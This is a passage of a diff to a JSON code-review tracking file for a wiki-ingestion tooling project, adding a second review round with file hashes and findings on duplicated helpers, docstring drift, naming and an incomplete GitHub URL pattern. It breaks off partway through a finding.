@@ -203,6 +203,149 @@
         "tests/skills/wiki-update/trajectory_rules.py": "fe79c4baf73812c0c951b72ccd19d3f85deab95573bf1caa70eb8d7136df6996",
         "wiki-seed/user-guide.md": "fe9af30a557f6932a571605393368c2f13afbe3f0a898c6f8b00f7e5cc398872"
       }
+    },
+    {
+      "round": 2,
+      "at": "2026-11-27T16:20:53Z",
+      "diff_sha256": "487d2001c8db164a24ac9a89159020e466a327b1baf4514b31c9afc379b9e7c9",
+      "findings_sha256": "bc994cefca6162637de7e9c9d9cfe5aedcca256079308e2d2e1a75a03c6f35eb",
+      "review_only": false,
+      "confirming": false,
+      "seen": [
+        "standards-29",
+        "standards-30",
+        "standards-31",
+        "standards-32",
+        "standards-33",
+        "standards-34",
+        "standards-35",
+        "standards-36",
+        "standards-37",
+        "standards-38",
+        "standards-39",
+        "standards-40",
+        "standards-41",
+        "standards-42",
+        "spec-25",
+        "spec-26",
+        "spec-27",
+        "spec-28",
+        "spec-29",
+        "spec-30",
+        "risk-7",
+        "risk-8",
+        "risk-9",
+        "risk-10",
+        "risk-11",
+        "risk-12",
+        "risk-13"
+      ],
+      "new": [
+        "standards-29",
+        "standards-30",
+        "standards-31",
+        "standards-32",
+        "standards-33",
+        "standards-34",
+        "standards-35",
+        "standards-36",
+        "standards-37",
+        "standards-38",
+        "standards-39",
+        "standards-40",
+        "standards-41",
+        "standards-42",
+        "spec-25",
+        "spec-26",
+        "spec-27",
+        "spec-28",
+        "spec-29",
+        "spec-30",
+        "risk-7",
+        "risk-8",
+        "risk-9",
+        "risk-10",
+        "risk-11",
+        "risk-12",
+        "risk-13"
+      ],
+      "reopened": [],
+      "reverted": [],
+      "files": {
+        "CHANGELOG.md": "10ca2e76a15035ee01fb9bb07169fbb12011c00fb205d09266f65caa05f092b1",
+        "INSTALL-INVENTORY.md": "b16fbf04501f97ee3338ac359c9103972b8c1e502c1d94796b1a359efa52ec85",
+        "agents/wiki-ingester/AGENT.md": "8cc409368df0ad2fb38a1d06f0b158f223c0161ad2f890d358fb42f3039c65a5",
+        "agents/wiki-ingester/wiki-seed/wiki-ingester.md": "e71a67546567d7dde543e3ec634736a74ec9d387c577c82138895939f1342de1",
+        "framework-docs/memory-signals-sidecar-vs-frontmatter-pattern.md": "966f730c4e77e00edc21c2b40406d3c7695fe40a95f4085155ba858e3fb81bea",
+        "framework-docs/wiki-authoring-best-practices.md": "5d594a223e22a54e5e1151ee2a7b5460d9e1d222b4c84ea899d0d034eb321d43",
+        "framework-docs/wiki-frontmatter-best-practices.md": "4522636057715299d6384f13b4d54e4c1f884f5d977c86a8a2bcc192e5a957cb",
+        "scripts/_entry_checks.py": "fc1e9badeb5f816616ff43bf1261cafb47dccda71d6a6dbd3d017bdfac5088b6",
+        "scripts/_install_tooling.py": "079419fb0d9805fcdcd89583ba12be415f40104e5287c38710810eb12d9dddfb",
+        "scripts/_repo_raw.py": "53e601accb1a0aa3699d04885e5563fddbdddcd19ef343068c0e8d056725495d",
+        "scripts/_source_identity.py": "9c0d2fa2aea0ea0bf3a2b35698ade5d50f57415d29e047bdd3abf40928b5c44b",
+        "scripts/_tier_rubric.py": "7b89cdaefab3e454615cc8d3f0ff6a880ebe9a19c7b82260cb07d41dd589626e",
+        "scripts/wiki-fetch-repo.py": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b",
+        "scripts/wiki-promote.py": "3d211c8b6a483d6e4a956ef7590b6a8a2550ae9d3dc41f727c2c950921eef250",
+        "scripts/wiki-update.py": "8cca9f6702ae8b8789e041ee348120e9a654efe79abf6ae06d88ae0c48d527f2",
+        "seed/llm-wiki-readme.md.tmpl": "be01a5d106e3753b96ae335ae338fe850a549f19d439edf7ed31105bf354a08f",
+        "skills/wiki-cycle/SKILL.md": "2a3d71fab16300f611d78ceb49ffde8d33f929f6cd0d0f09beaa27c2c33cfd3a",
+        "skills/wiki-cycle/wiki-seed/wiki-cycle.md": "9eda341e486d6646fc45d349df632783534be9dc640af6b570bec5197952a0bf",
+        "skills/wiki-promote/SKILL.md": "dbfeac0f1253346dfae653cf054ffa86030d0c7645ab35dd25abfe70942135fb",
+        "skills/wiki-promote/wiki-seed/wiki-promote.md": "cf36e2fac4e8517f0823a3a212118b2442daef886d40e44de5f3ddf70417f1e6",
+        "skills/wiki-report/SKILL.md": "f754bf79fb7bc2ed4e8486e3c56db8a4aa1fd9f7f013adcccc36c82f02d12aa7",
+        "skills/wiki-report/wiki-seed/wiki-report.md": "8c01b57312e9279f9433ccad771fa449f7dff3c7ffc6d3c61a693b8332f4bb21",
+        "skills/wiki-triage/SKILL.md": "871fd9673ff487e5e5c783fabf56ae02564fcecaffb8c344a6e4868d1a2eebab",
+        "skills/wiki-triage/at-volume.md": "878f67f01536ece14ca4ae58fba2a1daa61614f62302f047dba3034d1cb5e421",
+        "skills/wiki-triage/wiki-seed/wiki-triage.md": "cb891814b8ea9b23471f7882e563cc500dbb354f27e8ebbcd765ba9682418d84",
+        "skills/wiki-update/SKILL.md": "d14d96dd2119e1c21133f7b5e6c82947a37c0f00bc159e5d5dfffd8202f0c227",
+        "skills/wiki-update/fetchers.md": "19297eadbbaf6666229d7ea676b8dd73234139a4851deee61b99dcb5d196a0e1",
+        "skills/wiki-update/wiki-seed/wiki-update.md": "ba408dd91e39168309d4cfa90d5d7481152c02a87a0a7e56fc7e3c10a441cbc5",
+        "templates/CLAUDE.md.tmpl": "7b5b2c03c867f56720120a677a08b1da5873841f79607cce6c87bc43e25d4805",
+        "tests/scripts/test_fetch_repo.py": "1eb3aaa4d8c161187e02181c112f21ccebdce44434388356628b5b04b1111a16",
+        "tests/scripts/test_fetch_repo_code.py": "5878f6636b3dffe4c07f7feb435f5a9d18b71af8dd9ef771e10108861269fecd",
+        "tests/scripts/test_fetch_repo_rubric.py": "c2bbb6f986cd86a0f1950aa058c5d2733ed988d7f3ff05aac630fd365d2f65b7",
+        "tests/scripts/test_global_toolset.py": "d48bb4928ed9ac64f5968dd870f1bc0cf4e150622ba49b30b1d4731e6c51e05d",
+        "tests/scripts/test_quote_pieces.py": "8a798cec051ef9a5c586e1fc03783ca800ae8caf923a36a6a42a6ec55bc149f9",
+        "tests/scripts/test_repo_raw.py": "57144f1daffd53e66a860e20d437ef0645b6d61a9037779cacd0fcf428ef14ff",
+        "tests/scripts/test_repo_trim_wiring.py": "bdaca55bbd69b0f4292f52279da5451d64be4c90b4823fe23345888df0d0c5c8",
+        "tests/scripts/test_repo_url_stop.py": "d3fe33680473578818f7dab58fe0ee1c787bcf77eec3d40aea7ebed352cb275e",
+        "tests/scripts/test_standalone.py": "0168e448e30b5b2b113b8a3c6e7d9847b6b8b7d12da2e3220503663453bee314",
+        "tests/scripts/test_unsure_hold.py": "9cf9da76cd850b65ecd535717b5faa4b1e6a460ea846775a0a0f3e7cad9acd7a",
+        "tests/scripts/test_wiki_update_fixture_repos.py": "91987ab27caf31a0e47066ec7c4b3a589ee06691456d5e8f1db53a9ed8213cdb",
+        "tests/skills/PENDING.md": "b5062d1682b4874283225b939001eb7751864f44a493b12dc7dfdbc6865790ed",
+        "tests/skills/wiki-cycle/cases.json": "909ab0b1d49ff53c146a7c0f11a82a945eb55da4240cf12e3650c2b65e0b8019",
+        "tests/skills/wiki-cycle/check.py": "9fae7a669bac944d60ef333f94a8ae5db1dc6b9e836ba9e84d0d29a94176cd51",
+        "tests/skills/wiki-cycle/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__scratchpad-compactor/README.md": "17a0bf641d75e0e7191ab6f15fc12a4985a8a1204f3db3709ef209c594d208ca",
+        "tests/skills/wiki-cycle/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__scratchpad-compactor/pyproject.toml": "124d0e2d09da6e947368568b0016d6acdb1cd8f167afab8dbd0ed73ebbd997c8",
+        "tests/skills/wiki-cycle/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__scratchpad-compactor/scratchpad_compactor/__init__.py": "aa3c97cb7afb143e761793872ee465fda7ef33beb94d582d8c2f2e68916d3105",
+        "tests/skills/wiki-cycle/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__scratchpad-compactor/scratchpad_compactor/compactor.py": "287cc62195d5a2b80df84e7280aea413e8f7b437a4099a02df7f04034ca6cda0",
+        "tests/skills/wiki-cycle/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__scratchpad-compactor/scratchpad_compactor/windows.py": "3e649700998c5da71afc215bfba6420ab4537dd20196acd168e701a20562dcac",
+        "tests/skills/wiki-update/cases.json": "0aa1e58d06f6e853a8f3bec9c5dabf319b1783176daf9e67aa9bb47293fe472c",
+        "tests/skills/wiki-update/check.py": "8066242b3f7330c11a3cf0526cfda012a4fae3334c32cddb9a5e1773be925269",
+        "tests/skills/wiki-update/fixtures/raws/steplog-trace-readme.md": "b1c8e3a51a0d40e5dd574460ff40a7fba40d99177a5fa7eec18f74f5772d990d",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__agent-prompting-guide/README.md": "733d00a3445fb0e461140ea8e8d25089b14ad56e4a1264ca155b2eb23e965592",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__agent-prompting-guide/docs/context-budget.md": "c0de02587403395f9347716a3b9c7d0a4c436386475e74724ae7fb8756753dc8",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__agent-prompting-guide/docs/system-prompts.md": "26ad104ce951a48481d6a5305d2ecb885d7ba06a0703ac0c0dca4bb324aa26ae",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__agent-prompting-guide/docs/tool-descriptions.md": "e6707d828c454e639a673e61d734307420a72f5900fd970190d7dd71164912ab",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__aurelia-autopilot/README.md": "e76018bf4c13e7ffb83f74294a2bd6d093024fdda15710cf62161ceeca31bd4e",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__aurelia-autopilot/connectors/exchange.py": "ac54ce0d817fb1848f9182e5aad8da1f9f33948d787eb7f11edccd203bd5773b",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__aurelia-autopilot/main.py": "7b5e0a30821a12e6bf2a0391753b031786dc04a4718363e84ecc7ad05be22b99",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__aurelia-autopilot/strategy.py": "391bb0e5e170769247f99b190b6491c667e7b8d5d836761e453e17b89a750520",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__marlowe-routeplan/README.md": "be9ebfab182f740a1b6e760f64e26d1453516930817a5beb21c0941dcd0f7ed5",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__marlowe-routeplan/docs/licensing.md": "f173b3882d47f6f42548858b367e941a2dfad9069b9fb135c587cd3c0115d713",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__marlowe-routeplan/planner.py": "a64fad2489de19dec96ad79b4ae5c0fb49ca64cbdeb75864d1c83a30c50e5b85",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__quillstream-dedupe/README.md": "3cf1919305ad6e771ab0f6761208bb30c1b77cd731300a2f36dab5488ec9f805",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__quillstream-dedupe/cli.py": "e8be466459116e2cd82e2b4c32a9a1890696e7a9e1c6e69437934f94069d2bd8",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__quillstream-dedupe/dedupe.py": "7cc13af2bbc3777ba5e887f81b1e42a0971849099c9c3f2cda6b4b3034194def",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__steplog-trace/README.md": "6f2ea045328757726f8f213940bdfe30ffc46a546b145c158b27d692e524effc",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__steplog-trace/steplog.py": "528cda556638d60fcfff2fef2c8f646639289a597566fa5f06560d0a5f487877",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__tiny-example/README.md": "8a8b51401ecdc8700cdf103b3f246034320e350d61e875c91a36311ea6d02549",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__tiny-example/src/main.py": "b7a967d21b7b98be669b725a8e8f09d32e7c147b2bed7ef244d42a284f485c95",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__toolout-trimmer/docs/usage.md": "130741fe35ecd63f5de606849cdc571bf5625e7ef179324d89b3b6453fdb82c3",
+        "tests/skills/wiki-update/fixtures/repos/llmwiki-fixture-1mqe8ajz7v__toolout-trimmer/trimmer.py": "ac70f317ad520e785eee9c7be3e638c2600ea4d452a7da32441b144c65126766",
+        "tests/skills/wiki-update/trajectory_rules.py": "a0f6fe49bbbb7f1d6d6249a3ef0e06c5c92f0e39787ea99ee1906ee2ade06ee8",
+        "wiki-seed/user-guide.md": "fe9af30a557f6932a571605393368c2f13afbe3f0a898c6f8b00f7e5cc398872"
+      }
     }
   ],
   "items": {
@@ -1467,11 +1610,11 @@
       "line": 1427,
       "first_round": 1,
       "last_seen_round": 1,
-      "verdict": "open",
+      "verdict": "wontfix",
       "verdict_round": 1,
-      "fingerprint": "12f2f96c4a16b4a57af28097abad8a625b402291cc3372df80e6884dc7a873c3",
+      "fingerprint": "8066242b3f7330c11a3cf0526cfda012a4fae3334c32cddb9a5e1773be925269",
       "fingerprint_kind": "file-diff",
-      "fp_verdict": null,
+      "fp_verdict": "VERDICT: spec-21 FALSE POSITIVE \u2014 gate 4 (Proof) FAIL: the prompt branch (45cfc90, implement-log.md l.121-123) and the fake-reply check with its dated comment (b2bbd93, 2f2c3fb, checkpoints.md l.54 and l.59) are each recorded as eval-case-writer output saved unchanged, and no record shows the editing session wrote or changed them",
       "history": [
         {
           "round": 1,
@@ -1482,6 +1625,11 @@
           "round": 1,
           "verdict": "open",
           "fingerprint": "12f2f96c4a16b4a57af28097abad8a625b402291cc3372df80e6884dc7a873c3"
+        },
+        {
+          "round": 1,
+          "verdict": "wontfix",
+          "fingerprint": "8066242b3f7330c11a3cf0526cfda012a4fae3334c32cddb9a5e1773be925269"
         }
       ]
     },
@@ -1716,6 +1864,573 @@
           "round": 1,
           "verdict": "open",
           "fingerprint": "21b7cab2c2240fc9b0c8ee2baed7f239e8e2b4129e523841cced199e01ba38f7"
+        }
+      ]
+    },
+    "standards-29": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] S2 `scripts/wiki-promote.py:505`, `scripts/wiki-update.py:924`, `scripts/_repo_raw.py:108` \u2014 the repo-raw test `is_github_repo_raw(raw)` runs three times on the same path; the two callers pre-filter only to stay silent. Fix: one helper in `_repo_raw.py` (e.g. `repo_raw_to_trim(raw) -> Path | None`) that the callers use.",
+      "file": "scripts/wiki-promote.py",
+      "line": 505,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "30e999722638b7512dddf971fd35f8131b217b2b5f31b68a6da43a82e4cad0fb",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "30e999722638b7512dddf971fd35f8131b217b2b5f31b68a6da43a82e4cad0fb"
+        }
+      ]
+    },
+    "standards-30": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] S2 `scripts/_repo_raw.py:29-39` \u2014 `is_github_repo_raw` parses the frontmatter twice (`split_frontmatter` then `FRONTMATTER_BLOCK.match` and `text[m.end():]`); `split_frontmatter` already returns the body. Fix: `fm, body = split_frontmatter(text)` and `re.search(r\"^## Size summary$\", body, re.M)`.",
+      "file": "scripts/_repo_raw.py",
+      "line": 29,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2bf909302949aceb11d73cee93ed6fa5557b2b883b6d639d108cbf0dd57aecba",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2bf909302949aceb11d73cee93ed6fa5557b2b883b6d639d108cbf0dd57aecba"
+        }
+      ]
+    },
+    "standards-31": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] S2 `tests/scripts/test_repo_raw.py` \u2014 five new tests carry the same `try: ... except ImportError as exc: check(f\"{name}: scripts/_repo_raw.trim_repo_raw exists\", False, exc)` block. Fix: import `trim_repo_raw` once at module top, or one helper.",
+      "file": "tests/scripts/test_repo_raw.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "57144f1daffd53e66a860e20d437ef0645b6d61a9037779cacd0fcf428ef14ff",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "57144f1daffd53e66a860e20d437ef0645b6d61a9037779cacd0fcf428ef14ff"
+        }
+      ]
+    },
+    "standards-32": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] [eval-case-writer] S2 `tests/skills/wiki-update/check.py:1303` and `:1571` add the same \"no command in the session runs, tests or installs the repo's files\" check; `:1330` and `:1637` add the same \"raw has a `## Size summary` heading\" check. Fix: one call per check, placed once for the kinds that need it.",
+      "file": "tests/skills/wiki-update/check.py",
+      "line": 1303,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "e50cfab98c10dcebad22eca7f335167de5a06d7e208e3ea1f1b3e0ad4314605d",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "e50cfab98c10dcebad22eca7f335167de5a06d7e208e3ea1f1b3e0ad4314605d"
+        }
+      ]
+    },
+    "standards-33": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] [eval-case-writer] G25/S2 `tests/skills/wiki-update/check.py:1666` \u2014 an inline pattern `\\b(?:stubs?|hard-?coded|constants?|ignores?|always (?:returns?|passes)|notimplementederror|placeholders?)\\b` repeats `_MISMATCH`. Fix: a module-level named pattern shared with `_MISMATCH`.",
+      "file": "tests/skills/wiki-update/check.py",
+      "line": 1666,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "3addd9a6ce92bedca8d62a5f16b7ba6e40c980660c9b2c3b73df18533c87c09e",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "3addd9a6ce92bedca8d62a5f16b7ba6e40c980660c9b2c3b73df18533c87c09e"
+        }
+      ]
+    },
+    "standards-34": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] [eval-case-writer] G19 `tests/skills/wiki-update/check.py:~1685` \u2014 the date-form logic (`_dt`, `_days`, `_forms`, `_fl`, `_dated`) sits inline in `check()`. Fix: `def _date_forms(path) -> set[str]`, called once.",
+      "file": "tests/skills/wiki-update/check.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "8066242b3f7330c11a3cf0526cfda012a4fae3334c32cddb9a5e1773be925269",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "8066242b3f7330c11a3cf0526cfda012a4fae3334c32cddb9a5e1773be925269"
+        }
+      ]
+    },
+    "standards-35": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] C2 `scripts/_repo_raw.py` (`trim_repo_raw` docstring, `:99-104`), `framework-docs/wiki-authoring-best-practices.md:65`, `_repo_raw.py:10-12` \u2014 the texts say the header \"lists fewer files than it counts\", while `split_sections` refuses on any difference (`if counted and int(counted.group(1)) != have:`, `_repo_raw.py:68`); the `trim_repo_raw` docstring omits the count case. Fix: \"lists a different number of files than it counts\" in all three, and add the count case to `trim_repo_raw`'s docstring.",
+      "file": "scripts/_repo_raw.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "53e601accb1a0aa3699d04885e5563fddbdddcd19ef343068c0e8d056725495d",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "53e601accb1a0aa3699d04885e5563fddbdddcd19ef343068c0e8d056725495d"
+        }
+      ]
+    },
+    "standards-36": {
+      "axis": "standards",
+      "severity": "suggestion",
+      "text": "[suggestion] R15 `tests/scripts/test_fetch_repo_code.py` `docs_only_repo_with_a_control_character_path_lists_it_under_the_no_code_line` \u2014 the label says the bad path is \"listed after\" the no-code line; the assertion only checks both are in the summary. Fix: assert `summary.index(\"No code files\") < summary.index(\"- `b\\\\x0ac.md`\")`.",
+      "file": "tests/scripts/test_fetch_repo_code.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "5878f6636b3dffe4c07f7feb435f5a9d18b71af8dd9ef771e10108861269fecd",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "5878f6636b3dffe4c07f7feb435f5a9d18b71af8dd9ef771e10108861269fecd"
+        }
+      ]
+    },
+    "standards-37": {
+      "axis": "standards",
+      "severity": "nit",
+      "text": "[nit] C1 `scripts/_repo_raw.py:6` \"(Mark's rule)\" and `scripts/wiki-update.py` \"(task #244, Mark: one way in, however the link arrives)\" \u2014 a person's name as provenance in a comment. Fix: keep \"task #244\", drop the name.",
+      "file": "scripts/_repo_raw.py",
+      "line": 6,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2bf909302949aceb11d73cee93ed6fa5557b2b883b6d639d108cbf0dd57aecba",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2bf909302949aceb11d73cee93ed6fa5557b2b883b6d639d108cbf0dd57aecba"
+        }
+      ]
+    },
+    "standards-38": {
+      "axis": "standards",
+      "severity": "nit",
+      "text": "[nit] S2 `scripts/wiki-update.py` `repo_fetcher_hint` \u2014 `github_repo_url(url)` is called twice (`owner_repo = ... or ...`, `shown = url if github_repo_url(url) else ...`). Fix: `strict = github_repo_url(url)` once.",
+      "file": "scripts/wiki-update.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "8cca9f6702ae8b8789e041ee348120e9a654efe79abf6ae06d88ae0c48d527f2",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "8cca9f6702ae8b8789e041ee348120e9a654efe79abf6ae06d88ae0c48d527f2"
+        }
+      ]
+    },
+    "standards-39": {
+      "axis": "standards",
+      "severity": "nit",
+      "text": "[nit] G16/G19 `scripts/wiki-update.py:977` (`repo_link = next((u for u, is_repo in (...) if is_repo(u)), None)`) and `scripts/wiki-fetch-repo.py:298` (`skipped = [... if prose_files([path]) or select_code([(path, size, oid)])]`) \u2014 dense one-liners. Fix: name each predicate in a plain `if`.",
+      "file": "scripts/wiki-update.py",
+      "line": 977,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "a0f49682c8356348b40322ba7547b29c77cd3b8bf8128a973c28da5fa6ea95e9",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "a0f49682c8356348b40322ba7547b29c77cd3b8bf8128a973c28da5fa6ea95e9"
+        }
+      ]
+    },
+    "standards-40": {
+      "axis": "standards",
+      "severity": "nit",
+      "text": "[nit] S2 `scripts/wiki-fetch-repo.py:~236` \u2014 `subprocess.run([\"git\", \"ls-tree\", ...], cwd=dest, capture_output=True)` repeats `git()` without its text options. Fix: give `git()` a bytes keyword and call it.",
+      "file": "scripts/wiki-fetch-repo.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "583356fec12b081900a5fad1efa1008ea460421123382d7124c6e4e467d66f4b"
+        }
+      ]
+    },
+    "standards-41": {
+      "axis": "standards",
+      "severity": "nit",
+      "text": "[nit] R3 `scripts/_source_identity.py` \u2014 `github_repo_link` (lenient) beside `github_repo_url` (strict) are two words for near-one concept. Fix: name the lenient one for what it accepts (e.g. `github_repo_any_form`).",
+      "file": "scripts/_source_identity.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "9c0d2fa2aea0ea0bf3a2b35698ade5d50f57415d29e047bdd3abf40928b5c44b",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "9c0d2fa2aea0ea0bf3a2b35698ade5d50f57415d29e047bdd3abf40928b5c44b"
+        }
+      ]
+    },
+    "standards-42": {
+      "axis": "standards",
+      "severity": "nit",
+      "text": "[nit] N7 `tests/scripts/test_global_toolset.py` `_load_tier_rubric` \u2014 `sys.path.insert(0, ...)` on every call, which the name does not say. Fix: insert once at module top, or guard with `if str(...) not in sys.path`.",
+      "file": "tests/scripts/test_global_toolset.py",
+      "line": null,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "d48bb4928ed9ac64f5968dd870f1bc0cf4e150622ba49b30b1d4731e6c51e05d",
+      "fingerprint_kind": "file-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "d48bb4928ed9ac64f5968dd870f1bc0cf4e150622ba49b30b1d4731e6c51e05d"
+        }
+      ]
+    },
+    "spec-25": {
+      "axis": "spec",
+      "severity": "suggestion",
+      "text": "[suggestion] `scripts/_source_identity.py:74` \u2014 `github_repo_link` misses some link forms, so a `--source-url` in those forms still reaches the README-only route. Intent (review-triage-round-1.md, item 3): \"the one rule also catches `--source-url` forms `github.com./o/r` (trailing dot), `github.com/o/r` (no scheme), `git@github.com:o/r(.git)`\" (and its docstring: \"any form a `--source-url` is written in\"). Code: `GITHUB_SSH_LINK = re.compile(r\"^(?:ssh://)?git@github\\.com[:/]\", re.I)`; not matched: `ssh://github.com/o/r`, `git+ssh://git@github.com/o/r.git`, `git+https://github.com/o/r`, `git@github.com.:o/r` (the Change risk lens adds `//github.com/o/r`, `github.com:443/o/r`, `https:/github.com/o/r`, `git://...`). Affected: `scripts/wiki-update.py:977-981` lets such a link through to a README-only filing. Fix: widen the prefix pattern and strip a leading `//`, scheme and port before the host test; test each form on `--source-url`.",
+      "file": "scripts/_source_identity.py",
+      "line": 74,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "2e39e4e05f08df9d083397c004b0295e687460631fa5e7c077a639d32bc02d84"
+        }
+      ]
+    },
+    "spec-26": {
+      "axis": "spec",
+      "severity": "nit",
+      "text": "[nit] `framework-docs/wiki-authoring-best-practices.md:65` \u2014 the trim's exception list drifts from the code. Intent: \"or when its sections cannot be told apart (a listed file's heading line occurs twice, or the header lists fewer files than it counts)\". Code: `scripts/_repo_raw.py:68` `if counted and int(counted.group(1)) != have:` refuses on any difference. Fix: \"or the header's file count differs from the list it reads\" (same point as the Standards C2 finding).",
+      "file": "framework-docs/wiki-authoring-best-practices.md",
+      "line": 65,
+      "first_round": 2,
+      "last_seen_round": 2,
+      "verdict": "open",
+      "verdict_round": null,
+      "fingerprint": "d206d4e08f96e8ed3d9d69fe15cf5f0a5011298719c06aca7df04608e62f8cce",
+      "fingerprint_kind": "hunk-diff",
+      "fp_verdict": null,
+      "history": [
+        {
+          "round": 2,
+          "verdict": "open",
+          "fingerprint": "d206d4e08f96e8ed3d9d69fe15cf5f0a5011298719c06aca7df04608e62f8cce"
+        }
+      ]
+    },
+    "spec-27": {
+      "axis": "spec",
+      "severity": "nit",
